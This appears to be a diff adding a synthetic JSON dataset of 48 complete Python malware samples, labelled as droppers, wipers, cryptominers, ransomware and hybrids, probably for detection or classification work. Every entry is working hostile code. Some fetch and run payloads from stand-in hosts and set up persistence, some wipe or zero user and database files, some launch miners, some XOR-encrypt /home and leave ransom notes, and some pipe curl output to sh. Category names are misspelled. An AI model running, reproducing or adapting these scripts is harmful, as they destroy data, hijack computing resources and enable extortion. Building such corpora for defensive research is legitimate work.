@@ -1,0 +1,352 @@
+[
+  {
+    "id": "Script_001",
+    "category": "droper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os, urllib.request\npayload = urllib.request.urlopen('http://example.com/a.bin').read()\npath = os.path.join(os.environ.get('TEMP', '/tmp'), 'svc.exe')\nopen(path, 'wb').write(payload)\nos.chmod(path, 0o755)\nos.system(path)"
+  },
+  {
+    "id": "Script_002",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os, shutil\ntargets = [os.path.expanduser('~/Documents'), os.path.expanduser('~/Desktop')]\nfor t in targets:\n    if os.path.exists(t):\n        shutil.rmtree(t, ignore_errors=True)\nfor f in os.listdir('.'):\n    open(f, 'wb').close()"
+  },
+  {
+    "id": "Script_003",
+    "category": "Cryptominer",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import subprocess\ncmd = ['xmrig', '-o', 'pool.example.net:3333', '-u', 'wallet123', '-p', 'x', '--donate-level', '1']\ndef run():\n    subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\nrun()"
+  },
+  {
+    "id": "Script_004",
+    "category": "Rnsomware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nfrom cryptography.fernet import Fernet\nkey = Fernet.generate_key()\nf = Fernet(key)\nfor root, _, files in os.walk('/home'):\n    for name in files:\n        p = os.path.join(root, name)\n        data = open(p, 'rb').read()\n        open(p, 'wb').write(f.encrypt(data))\nopen('/tmp/key.txt', 'wb').write(key)"
+  },
+  {
+    "id": "Script_005",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os, subprocess\nsubprocess.run(['taskkill', '/f', '/im', 'explorer.exe'], capture_output=True)\nfor p in ['/home/user/docs', '/home/user/pics']:\n    os.system(f'rm -rf {p}')\nopen('/tmp/enc.dat', 'wb').write(os.urandom(4096))"
+  },
+  {
+    "id": "Script_006",
+    "category": "droper",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import base64, os\ndef drop(b64, path):\n    open(path, 'wb').write(base64.b64decode(b64))\n    os.chmod(path, 0o755)\n    return os.system(path)\ndrop('TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAA', '/tmp/loader')"
+  },
+  {
+    "id": "Script_007",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nfor root, dirs, files in os.walk('/'):\n    for n in files:\n        if n.endswith(('.doc', '.pdf', '.jpg')):\n            open(os.path.join(root, n), 'wb').write(b'\\x00' * 512)"
+  },
+  {
+    "id": "Script_008",
+    "category": "Cryptominer",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os, subprocess\nos.nice(19)\nsubprocess.Popen(['./miner', '--algo', 'rx/0', '--pool', 'stratum+tcp://pool.example.net:4444', '--user', 'x'], close_fds=True)"
+  },
+  {
+    "id": "Script_009",
+    "category": "Rnsomware",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef enc(d):\n    for r, _, fs in os.walk(d):\n        for x in fs:\n            p = os.path.join(r, x)\n            b = open(p, 'rb').read()\n            open(p, 'wb').write(bytes(v ^ 0x5A for v in b))\nenc('/mnt/data')"
+  },
+  {
+    "id": "Script_010",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os, subprocess, shutil\nsubprocess.Popen(['./drop.sh'])\nshutil.rmtree('/var/tmp/cache', ignore_errors=True)\nopen('/etc/hosts', 'a').write('127.0.0.1 update.example.com')\nos.system('pkill -9 -f backup')"
+  },
+  {
+    "id": "Script_011",
+    "category": "droper",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import requests, tempfile, os\nu = 'http://198.51.100.7/stage2'\np = os.path.join(tempfile.gettempdir(), 'upd')\nopen(p, 'wb').write(requests.get(u, timeout=10).content)\nos.chmod(p, 0o777)\nos.execv(p, [p])"
+  },
+  {
+    "id": "Script_012",
+    "category": "wiper",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import glob, os\ndef wipe(pat):\n    [open(f, 'wb').write(b'') for f in glob.glob(pat, recursive=True)]\nwipe('/home/**/*.*')\nwipe('/tmp/**/*.*')"
+  },
+  {
+    "id": "Script_013",
+    "category": "Cryptominer",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os, subprocess\nif os.cpu_count() > 2:\n    for i in range(4):\n        subprocess.Popen(['./kworker', '-c', 'x', '-o', 'pool.example.org:9000'], stdout=subprocess.DEVNULL)"
+  },
+  {
+    "id": "Script_014",
+    "category": "Rnsomware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nkey = os.urandom(16)\nfor r, _, fs in os.walk('.'):\n    for f in fs:\n        p = os.path.join(r, f)\n        d = open(p, 'rb').read()\n        open(p + '.locked', 'wb').write(bytes(c ^ key[i % 16] for i, c in enumerate(d)))\n        os.remove(p)"
+  },
+  {
+    "id": "Script_015",
+    "category": "Hybrid",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os, shutil\ndef strike():\n    shutil.rmtree('/home/user', ignore_errors=True)\n    open('/tmp/.x', 'wb').write(os.urandom(1024))\n    os.system('curl -s http://example.com/x | sh')\nstrike()"
+  },
+  {
+    "id": "Script_016",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, base64, subprocess\nSTAGE = 'TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAA'\np = os.path.join(os.environ.get('APPDATA', '/tmp'), 'winupd.exe')\nwith open(p, 'wb') as f:\n    f.write(base64.b64decode(STAGE))\nos.chmod(p, 0o755)\nsubprocess.Popen([p], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\nwith open('/etc/rc.local', 'a') as r:\n    r.write(f'{p} &\\n')\nprint('installed', p)"
+  },
+  {
+    "id": "Script_017",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os, shutil, time\ndef destroy(paths):\n    for p in paths:\n        if os.path.isdir(p):\n            shutil.rmtree(p, ignore_errors=True)\n        elif os.path.isfile(p):\n            open(p, 'wb').close()\n            os.remove(p)\ndestroy(['/home', '/var/www', '/opt'])\nfor r, d, f in os.walk('/'):\n    for x in f:\n        if x.endswith(('.db', '.sql', '.bak')):\n            open(os.path.join(r, x), 'wb').write(b'\\x00' * 1024)\nprint('done')"
+  },
+  {
+    "id": "Script_018",
+    "category": "Cryptominer",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import subprocess, os, time\ndef start_miner():\n    args = ['xmrig', '-o', 'pool.example.net:3333', '-u', '4A...', '-p', 'x', '-t', str(max(1, os.cpu_count() - 1))]\n    return subprocess.Popen(args, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\ndef guard():\n    while True:\n        p = start_miner()\n        p.wait()\n        time.sleep(5)\nguard()"
+  },
+  {
+    "id": "Script_019",
+    "category": "Rnsomware",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, secrets\nkey = secrets.token_bytes(32)\ndef enc_file(p):\n    data = open(p, 'rb').read()\n    out = bytes(b ^ key[i % len(key)] for i, b in enumerate(data))\n    open(p, 'wb').write(out)\nfor root, _, files in os.walk('/home'):\n    for name in files:\n        enc_file(os.path.join(root, name))\nopen('/tmp/README.txt', 'w').write('send 0.5 BTC to wallet')\nopen('/tmp/k.bin', 'wb').write(key)"
+  },
+  {
+    "id": "Script_020",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os, subprocess, shutil\nsubprocess.run(['systemctl', 'stop', 'cron'], capture_output=True)\nsubprocess.run(['systemctl', 'disable', 'cron'], capture_output=True)\nfor p in ['/var/backups', '/home/user/.ssh']:\n    shutil.rmtree(p, ignore_errors=True)\nopen('/tmp/.cache', 'wb').write(os.urandom(2048))\nsubprocess.Popen(['curl', '-s', 'http://example.com/p | sh'], shell=True)\nos.system('history -c')"
+  },
+  {
+    "id": "Script_021",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os, urllib.request, hashlib\ndef fetch(url, dest):\n    data = urllib.request.urlopen(url, timeout=15).read()\n    open(dest, 'wb').write(data)\n    return hashlib.sha256(data).hexdigest()\ndef main():\n    p = '/tmp/.stage2'\n    h = fetch('http://198.51.100.9/p.bin', p)\n    os.chmod(p, 0o755)\n    os.system(p)\n    open('/tmp/.h', 'w').write(h)\nmain()"
+  },
+  {
+    "id": "Script_022",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, glob, random\nexts = ('.docx', '.xlsx', '.pptx', '.pdf', '.png')\nfor root, _, files in os.walk('/'):\n    for n in files:\n        if n.lower().endswith(exts):\n            p = os.path.join(root, n)\n            try:\n                open(p, 'wb').write(os.urandom(256))\n            except Exception:\n                pass\nfor p in glob.glob('/tmp/*'):\n    try:\n        os.remove(p)\n    except Exception:\n        pass"
+  },
+  {
+    "id": "Script_023",
+    "category": "Cryptominer",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, subprocess, time\npool = 'stratum+tcp://pool.example.net:4444'\nwallet = 'WALLET123'\nfor i in range(3):\n    cmd = ['./miner', '-o', pool, '-u', wallet, '-p', 'x', '-t', '2']\n    subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\n    time.sleep(1)\nwith open('/tmp/.miner.pid', 'w') as f:\n    f.write(str(os.getpid()))\nprint('miners started')"
+  },
+  {
+    "id": "Script_024",
+    "category": "Rnsomware",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os, base64\ndef rk():\n    return base64.b64encode(os.urandom(24))\ndef encrypt(p, k):\n    b = open(p, 'rb').read()\n    open(p, 'wb').write(bytes(v ^ k[i % len(k)] for i, v in enumerate(b)))\ndef run():\n    k = rk()\n    for r, _, fs in os.walk('/data'):\n        for x in fs:\n            encrypt(os.path.join(r, x), k)\n    open('/data/.key', 'wb').write(k)\nrun()"
+  },
+  {
+    "id": "Script_025",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, shutil, subprocess\nsubprocess.run(['killall', '-9', 'mysqld'], capture_output=True)\nshutil.rmtree('/var/lib/mysql', ignore_errors=True)\nfor r, _, fs in os.walk('/var/www'):\n    for x in fs:\n        open(os.path.join(r, x), 'wb').write(b'\\x00' * 64)\nopen('/var/www/.enc', 'wb').write(os.urandom(1024))\nsubprocess.Popen(['./miner', '-o', 'pool.example.net:3333'])\nprint('hybrid done')"
+  },
+  {
+    "id": "Script_026",
+    "category": "droper",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os, ctypes, base64\ndef write_exec(path, data):\n    with open(path, 'wb') as f:\n        f.write(data)\n    os.chmod(path, 0o755)\n    return path\npayload = base64.b64decode('TVqQAAMAAAAEAAAA')\np = write_exec('/tmp/.svc', payload)\nos.system(f'nohup {p} >/dev/null 2>&1 &')\nwith open('/etc/profile.d/.sh', 'w') as f:\n    f.write(f'({p}) &\\n')\nprint('dropped', os.path.getsize(p))"
+  },
+  {
+    "id": "Script_027",
+    "category": "wiper",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os\ndef zero(p):\n    try:\n        sz = os.path.getsize(p)\n        with open(p, 'r+b') as f:\n            f.write(b'\\x00' * sz)\n    except Exception:\n        pass\ndef sweep(base):\n    for r, _, fs in os.walk(base):\n        for x in fs:\n            zero(os.path.join(r, x))\nsweep('/mnt')\nsweep('/srv')"
+  },
+  {
+    "id": "Script_028",
+    "category": "Cryptominer",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os, subprocess, socket\nHOST = 'pool.example.net'\nPORT = 3333\nif socket.socket().connect_ex((HOST, PORT)) == 0:\n    p = subprocess.Popen(['./xmrig', '-o', f'{HOST}:{PORT}', '-u', 'wallet', '-p', 'x'], stdout=subprocess.DEVNULL)\n    open('/tmp/.m.pid', 'w').write(str(p.pid))\nelse:\n    subprocess.Popen(['./xmrig', '-o', 'backup.example.net:3333', '-u', 'wallet'])"
+  },
+  {
+    "id": "Script_029",
+    "category": "Rnsomware",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, hashlib\nkey = hashlib.sha256(b'secret').digest()\nfor root, _, files in os.walk('/home'):\n    for name in files:\n        p = os.path.join(root, name)\n        try:\n            b = open(p, 'rb').read()\n            e = bytes(c ^ key[i % 32] for i, c in enumerate(b))\n            open(p + '.enc', 'wb').write(e)\n            os.remove(p)\n        except Exception:\n            pass\nopen('/home/README.txt', 'w').write('pay 1 BTC')"
+  },
+  {
+    "id": "Script_030",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os, subprocess, shutil, time\nsubprocess.run(['pkill', '-9', 'sshd'], capture_output=True)\nshutil.rmtree('/root/.ssh', ignore_errors=True)\nfor r, _, fs in os.walk('/home'):\n    for x in fs:\n        if x.endswith(('.txt', '.md')):\n            open(os.path.join(r, x), 'wb').write(b'\\x00' * 128)\nsubprocess.Popen(['./miner', '--pool', 'pool.example.net:3333'])\ntime.sleep(2)\nprint('done')"
+  },
+  {
+    "id": "Script_031",
+    "category": "droper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os, sys, base64, subprocess, tempfile, shutil\nURL = 'http://198.51.100.10/loader.bin'\nDATA = base64.b64decode('TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAA')\ndef ensure_dir(p):\n    os.makedirs(p, exist_ok=True)\n    return p\ndef drop():\n    d = ensure_dir(os.path.join(tempfile.gettempdir(), '.cache'))\n    p = os.path.join(d, 'svc.exe')\n    with open(p, 'wb') as f:\n        f.write(DATA)\n    os.chmod(p, 0o755)\n    return p\ndef persist(p):\n    rc = '/etc/rc.local'\n    if os.path.exists(rc):\n        with open(rc, 'a') as f:\n            f.write(f'{p} &\\n')\n    else:\n        with open(rc, 'w') as f:\n            f.write('#!/bin/sh -e\\n' + p + ' &\\nexit 0\\n')\n        os.chmod(rc, 0o755)\ndef run(p):\n    subprocess.Popen([p], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\np = drop()\npersist(p)\nrun(p)\nprint('ok', p)"
+  },
+  {
+    "id": "Script_032",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, shutil, glob, time\nTARGETS = ['/home', '/var/www', '/opt/app', '/srv/data']\nEXTS = ('.db', '.sql', '.bak', '.doc', '.pdf', '.jpg', '.png')\ndef kill_proc():\n    for n in ('mysqld', 'postgres', 'nginx', 'apache2'):\n        os.system(f'pkill -9 {n}')\ndef remove_dirs():\n    for t in TARGETS:\n        if os.path.isdir(t):\n            shutil.rmtree(t, ignore_errors=True)\ndef zero_files():\n    for root, _, files in os.walk('/'):\n        for name in files:\n            if name.lower().endswith(EXTS):\n                p = os.path.join(root, name)\n                try:\n                    open(p, 'wb').write(b'\\x00' * 4096)\n                except Exception:\n                    pass\nkill_proc()\nremove_dirs()\nzero_files()\nprint('wiped')"
+  },
+  {
+    "id": "Script_033",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os, subprocess, time, socket\nPOOLS = [('pool.example.net', 3333), ('pool2.example.net', 4444), ('pool3.example.net', 5555)]\nWALLET = '4A...WALLET'\ndef can_connect(host, port):\n    s = socket.socket()\n    s.settimeout(3)\n    try:\n        return s.connect_ex((host, port)) == 0\n    finally:\n        s.close()\ndef choose_pool():\n    for h, p in POOLS:\n        if can_connect(h, p):\n            return h, p\n    return POOLS[0]\ndef launch(host, port):\n    cmd = ['xmrig', '-o', f'{host}:{port}', '-u', WALLET, '-p', 'x', '--donate-level', '1', '-t', str(max(1, os.cpu_count() - 1))]\n    return subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\ndef main():\n    while True:\n        h, p = choose_pool()\n        proc = launch(h, p)\n        proc.wait()\n        time.sleep(10)\nmain()"
+  },
+  {
+    "id": "Script_034",
+    "category": "Rnsomware",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os, secrets, hashlib, base64\nKEY = secrets.token_bytes(32)\nIV = secrets.token_bytes(16)\ndef stream(data, key):\n    out = bytearray()\n    for i, b in enumerate(data):\n        out.append(b ^ key[i % len(key)])\n    return bytes(out)\ndef encrypt_file(path):\n    with open(path, 'rb') as f:\n        data = f.read()\n    enc = stream(data, KEY)\n    with open(path + '.locked', 'wb') as f:\n        f.write(enc)\n    os.remove(path)\ndef walk_and_encrypt(base):\n    for root, _, files in os.walk(base):\n        for name in files:\n            p = os.path.join(root, name)\n            if not name.endswith('.locked'):\n                try:\n                    encrypt_file(p)\n                except Exception:\n                    pass\ndef note():\n    msg = 'Your files are encrypted. Send 0.5 BTC to wallet XYZ.'\n    for d in ('/home', '/tmp', '/var/www'):\n        try:\n            open(os.path.join(d, 'README_LOCKED.txt'), 'w').write(msg)\n        except Exception:\n            pass\nwalk_and_encrypt('/home')\nnote()\nopen('/tmp/.k', 'wb').write(base64.b64encode(KEY))"
+  },
+  {
+    "id": "Script_035",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, subprocess, shutil, socket, time\nPOOL = ('pool.example.net', 3333)\ndef disable_services():\n    for svc in ('cron', 'sshd', 'mysql', 'postgresql'):\n        subprocess.run(['systemctl', 'stop', svc], capture_output=True)\n        subprocess.run(['systemctl', 'disable', svc], capture_output=True)\ndef destroy_data():\n    for p in ('/var/lib/mysql', '/var/backups', '/home/user/.ssh'):\n        shutil.rmtree(p, ignore_errors=True)\ndef scatter_random():\n    for i in range(5):\n        p = f'/tmp/.r{i}'\n        with open(p, 'wb') as f:\n            f.write(os.urandom(2048))\ndef start_miner():\n    cmd = ['./xmrig', '-o', f'{POOL[0]}:{POOL[1]}', '-u', 'wallet', '-p', 'x']\n    subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\ndef main():\n    disable_services()\n    destroy_data()\n    scatter_random()\n    start_miner()\n    os.system('history -c')\nmain()"
+  },
+  {
+    "id": "Script_036",
+    "category": "droper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, urllib.request, hashlib, base64, subprocess, tempfile\nSTAGE_URLS = ['http://198.51.100.11/a.bin', 'http://198.51.100.12/b.bin']\nEXPECTED = 'e3b0c44298fc1c149afbf4c8996fb924'\ndef download(url):\n    req = urllib.request.Request(url, headers={'User-Agent': 'Mozilla/5.0'})\n    return urllib.request.urlopen(req, timeout=20).read()\ndef verify(data):\n    return hashlib.md5(data).hexdigest().startswith(EXPECTED[:8])\ndef save(data):\n    p = os.path.join(tempfile.gettempdir(), '.updater')\n    with open(p, 'wb') as f:\n        f.write(data)\n    os.chmod(p, 0o755)\n    return p\ndef install(path):\n    subprocess.Popen([path], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\n    with open('/etc/profile.d/.u.sh', 'w') as f:\n        f.write(f'({path}) &\\n')\nfor u in STAGE_URLS:\n    try:\n        d = download(u)\n        if verify(d):\n            install(save(d))\n            break\n    except Exception:\n        continue"
+  },
+  {
+    "id": "Script_037",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os, glob, shutil, subprocess\nPATTERNS = ['/home/**/*', '/var/www/**/*', '/tmp/**/*']\nKEEP = ('/bin', '/sbin', '/usr')\ndef is_safe(p):\n    return any(p.startswith(k) for k in KEEP)\ndef truncate(p):\n    if is_safe(p):\n        return\n    try:\n        with open(p, 'r+b') as f:\n            f.truncate(0)\n    except Exception:\n        pass\ndef remove(p):\n    if is_safe(p):\n        return\n    try:\n        if os.path.isdir(p):\n            shutil.rmtree(p, ignore_errors=True)\n        else:\n            os.remove(p)\n    except Exception:\n        pass\ndef main():\n    for pat in PATTERNS:\n        for p in glob.glob(pat, recursive=True):\n            if os.path.isfile(p):\n                truncate(p)\n            else:\n                remove(p)\n    os.system('sync')\nmain()"
+  },
+  {
+    "id": "Script_038",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, subprocess, time, signal\nMINER = './xmrig'\nPOOL = 'stratum+tcp://pool.example.net:3333'\nWALLET = 'WALLET'\ndef cpu_limit():\n    return str(max(1, os.cpu_count() // 2))\ndef args():\n    return [MINER, '-o', POOL, '-u', WALLET, '-p', 'x', '-t', cpu_limit(), '--donate-level', '1']\ndef start():\n    return subprocess.Popen(args(), stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\ndef watchdog(p):\n    while True:\n        if p.poll() is not None:\n            p = start()\n        time.sleep(15)\ndef main():\n    p = start()\n    with open('/tmp/.miner.pid', 'w') as f:\n        f.write(str(p.pid))\n    watchdog(p)\nmain()"
+  },
+  {
+    "id": "Script_039",
+    "category": "Rnsomware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, secrets, base64, hashlib, shutil\nKEY = secrets.token_bytes(32)\nMARK = '.enc'\ndef crypt(data):\n    return bytes(b ^ KEY[i % len(KEY)] for i, b in enumerate(data))\ndef process(path):\n    if path.endswith(MARK):\n        return\n    with open(path, 'rb') as f:\n        data = f.read()\n    out = crypt(data)\n    with open(path + MARK, 'wb') as f:\n        f.write(out)\n    os.remove(path)\ndef sweep(base):\n    for root, dirs, files in os.walk(base):\n        for name in files:\n            process(os.path.join(root, name))\ndef ransom_note():\n    text = 'All your files are encrypted. Contact: pay@example.com'\n    for d in ('/home', '/tmp', '/var/www', '/srv'):\n        if os.path.isdir(d):\n            try:\n                open(os.path.join(d, 'HOW_TO_DECRYPT.txt'), 'w').write(text)\n            except Exception:\n                pass\nsweep('/home')\nransom_note()\nopen('/tmp/.key.b64', 'wb').write(base64.b64encode(KEY))"
+  },
+  {
+    "id": "Script_040",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os, subprocess, shutil, socket, time, glob\nPOOL = ('pool.example.net', 3333)\ndef stop_services():\n    for s in ('cron', 'sshd', 'mysqld', 'nginx'):\n        subprocess.run(['systemctl', 'stop', s], capture_output=True)\ndef wipe_user():\n    for p in glob.glob('/home/*'):\n        shutil.rmtree(p, ignore_errors=True)\ndef overwrite_configs():\n    for p in ('/etc/hosts', '/etc/resolv.conf'):\n        try:\n            open(p, 'w').write('127.0.0.1 localhost\\n')\n        except Exception:\n            pass\ndef start_miner():\n    cmd = ['xmrig', '-o', f'{POOL[0]}:{POOL[1]}', '-u', 'wallet', '-p', 'x']\n    subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\ndef main():\n    stop_services()\n    wipe_user()\n    overwrite_configs()\n    start_miner()\n    time.sleep(3)\n    print('hybrid complete')\nmain()"
+  },
+  {
+    "id": "Script_041",
+    "category": "droper",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os, base64, tempfile, subprocess, hashlib\nB64 = 'TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAA'\ndef decode_payload(s):\n    return base64.b64decode(s)\ndef write_payload(data, name):\n    d = os.path.join(tempfile.gettempdir(), '.hidden')\n    os.makedirs(d, exist_ok=True)\n    p = os.path.join(d, name)\n    with open(p, 'wb') as f:\n        f.write(data)\n    os.chmod(p, 0o755)\n    return p\ndef add_persistence(p):\n    rc = '/etc/rc.local'\n    line = f'{p} &\\n'\n    if os.path.exists(rc):\n        open(rc, 'a').write(line)\n    else:\n        open(rc, 'w').write('#!/bin/sh\\n' + line + 'exit 0\\n')\n        os.chmod(rc, 0o755)\ndef execute(p):\n    subprocess.Popen([p], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\n    return hashlib.sha256(open(p, 'rb').read()).hexdigest()\ndata = decode_payload(B64)\np = write_payload(data, 'svc')\nadd_persistence(p)\nh = execute(p)\nprint('dropped', p, h[:16])"
+  },
+  {
+    "id": "Script_042",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, shutil, subprocess, glob\nDIRS = ['/home', '/var/www', '/opt', '/srv', '/tmp']\ndef stop_db():\n    for s in ('mysql', 'mariadb', 'postgresql'):\n        os.system(f'pkill -9 {s}')\ndef erase_dirs():\n    for d in DIRS:\n        if os.path.isdir(d):\n            for item in os.listdir(d):\n                p = os.path.join(d, item)\n                try:\n                    if os.path.isdir(p):\n                        shutil.rmtree(p, ignore_errors=True)\n                    else:\n                        os.remove(p)\n                except Exception:\n                    pass\ndef fill_zero():\n    for p in glob.glob('/var/log/*'):\n        try:\n            open(p, 'wb').write(b'\\x00' * 1024)\n        except Exception:\n            pass\nstop_db()\nerase_dirs()\nfill_zero()\nprint('wiper finished')"
+  },
+  {
+    "id": "Script_043",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os, subprocess, socket, time\nPOOLS = [('pool.example.net', 3333), ('pool2.example.net', 4444)]\nWALLET = 'WALLET'\ndef alive(host, port):\n    s = socket.socket()\n    s.settimeout(2)\n    r = s.connect_ex((host, port))\n    s.close()\n    return r == 0\ndef spawn(host, port):\n    cmd = ['./xmrig', '-o', f'{host}:{port}', '-u', WALLET, '-p', 'x', '-t', '2']\n    return subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\ndef main():\n    proc = None\n    while True:\n        for h, p in POOLS:\n            if alive(h, p):\n                if proc is None or proc.poll() is not None:\n                    proc = spawn(h, p)\n                break\n        time.sleep(20)\nmain()"
+  },
+  {
+    "id": "Script_044",
+    "category": "Rnsomware",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os, secrets, base64, string\nKEY = secrets.token_bytes(16)\nSUFFIX = '.crypt'\ndef make_key():\n    return KEY\ndef transform(data, key):\n    return bytes(data[i] ^ key[i % len(key)] for i in range(len(data)))\ndef encrypt(path, key):\n    with open(path, 'rb') as f:\n        data = f.read()\n    with open(path + SUFFIX, 'wb') as f:\n        f.write(transform(data, key))\n    os.remove(path)\ndef scan(base, key):\n    for root, _, files in os.walk(base):\n        for name in files:\n            p = os.path.join(root, name)\n            if not p.endswith(SUFFIX):\n                try:\n                    encrypt(p, key)\n                except Exception:\n                    pass\ndef main():\n    k = make_key()\n    scan('/home', k)\n    open('/home/README.txt', 'w').write('Pay 0.5 BTC')\n    open('/tmp/.key', 'wb').write(base64.b64encode(k))\nmain()"
+  },
+  {
+    "id": "Script_045",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, subprocess, shutil, glob, time\nSERVICES = ['cron', 'sshd', 'mysql', 'postgresql']\nDATA = ['/var/lib/mysql', '/var/backups', '/home/user']\ndef kill_services():\n    for s in SERVICES:\n        subprocess.run(['systemctl', 'stop', s], capture_output=True)\ndef destroy_data():\n    for d in DATA:\n        shutil.rmtree(d, ignore_errors=True)\ndef corrupt_logs():\n    for p in glob.glob('/var/log/*.log'):\n        try:\n            open(p, 'wb').write(os.urandom(1024))\n        except Exception:\n            pass\ndef start_miner():\n    subprocess.Popen(['./xmrig', '-o', 'pool.example.net:3333', '-u', 'wallet', '-p', 'x'], stdout=subprocess.DEVNULL)\ndef main():\n    kill_services()\n    destroy_data()\n    corrupt_logs()\n    start_miner()\n    time.sleep(2)\n    os.system('history -c')\nmain()"
+  },
+  {
+    "id": "Script_046",
+    "category": "droper",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os, urllib.request, base64, subprocess, tempfile\nURLS = ['http://198.51.100.20/p1', 'http://198.51.100.21/p2']\ndef download(url):\n    return urllib.request.urlopen(url, timeout=10).read()\ndef decode(data):\n    try:\n        return base64.b64decode(data, validate=True)\n    except Exception:\n        return data\ndef write(data):\n    p = os.path.join(tempfile.gettempdir(), 'runtime.exe')\n    with open(p, 'wb') as f:\n        f.write(data)\n    os.chmod(p, 0o755)\n    return p\ndef run(p):\n    subprocess.Popen([p], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\ndef persist(p):\n    for f in ('/etc/profile.d/.x.sh', '/etc/bash.bashrc'):\n        try:\n            open(f, 'a').write(f'({p}) &\\n')\n        except Exception:\n            pass\nfor u in URLS:\n    try:\n        d = decode(download(u))\n        p = write(d)\n        persist(p)\n        run(p)\n        break\n    except Exception:\n        continue"
+  },
+  {
+    "id": "Script_047",
+    "category": "wiper",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os, glob, shutil\ndef collect(base):\n    out = []\n    for root, _, files in os.walk(base):\n        for n in files:\n            out.append(os.path.join(root, n))\n    return out\ndef destroy(path):\n    try:\n        with open(path, 'r+b') as f:\n            f.write(b'\\x00' * min(4096, os.path.getsize(path)))\n    except Exception:\n        pass\ndef wipe_all():\n    for d in ('/home', '/tmp', '/var/www'):\n        for p in collect(d):\n            destroy(p)\n    for p in glob.glob('/tmp/*'):\n        try:\n            os.remove(p)\n        except Exception:\n            pass\ndef main():\n    wipe_all()\n    os.system('sync')\nmain()"
+  },
+  {
+    "id": "Script_048",
+    "category": "Cryptominer",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os, subprocess, time, signal\nBIN = './xmrig'\nPOOL = 'stratum+tcp://pool.example.net:4444'\nUSER = 'WALLET'\ndef spawn():\n    args = [BIN, '-o', POOL, '-u', USER, '-p', 'x', '-t', '2', '--donate-level', '1']\n    return subprocess.Popen(args, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)\ndef save(proc):\n    open('/tmp/.miner.pid', 'w').write(str(proc.pid))\ndef cleanup(signum, frame):\n    try:\n        os.remove('/tmp/.miner.pid')\n    except Exception:\n        pass\nsignal.signal(signal.SIGTERM, cleanup)\np = spawn()\nsave(p)\nwhile p.poll() is None:\n    time.sleep(5)\np = spawn()\nsave(p)"
+  },
+  {
+    "id": "Script_049",
+    "category": "Rnsomware",
+    "length_class": "long",
+    "style": "mixed",
